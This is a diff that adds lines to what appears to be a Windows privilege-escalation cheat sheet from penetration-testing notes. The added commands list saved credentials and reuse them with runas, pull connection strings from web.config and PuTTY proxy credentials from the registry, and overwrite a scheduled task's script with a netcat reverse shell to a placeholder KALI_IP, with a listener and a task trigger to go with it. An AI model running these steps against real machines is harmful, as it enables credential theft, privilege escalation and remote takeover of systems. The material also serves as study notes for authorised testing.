@@ -26,6 +26,12 @@ whoami /priv
 net user %USERNAME%
 net localgroup administrators
 
+cmdkey /list
+runas /savecred /user:admin cmd.exe 
+
+# IIS Configuration 
+type C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Config\web.config | findstr connectionString
+
 # System info
 systeminfo
 systeminfo | findstr /i 'OS Name OS Version Hotfix'
@@ -35,6 +41,15 @@ Get-Service | Where-Object {$_.Status -eq 'Running'}
 wmic service get name,displayname,pathname,startmode | findstr /i auto
 
 # Scheduled tasks
+schtasks /query /tn vulntask /fo list /v
+# example 
+icacls C:\tasks\schtask.bat
+echo C:\tools\nc64.exe -e cmd.exe KALI_IP 4444 > C:\tasks\schtask.bat
+
+nc -lvnp 4444 # kali
+schtasks /run /tn vulntask
+
+
 schtasks /query /fo LIST /v | findstr /i 'task name run as task to run'
 
 # Interesting files
@@ -48,6 +63,9 @@ reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallEle
 
 # Network
 ipconfig /all && netstat -ano
+
+# Retrieve Credentials from PuTTY
+reg query HKEY_CURRENT_USER\Software\SimonTatham\PuTTY\Sessions\ /f "Proxy" /s
 ```
 
 ## 11.3 Token Privilege Abuse
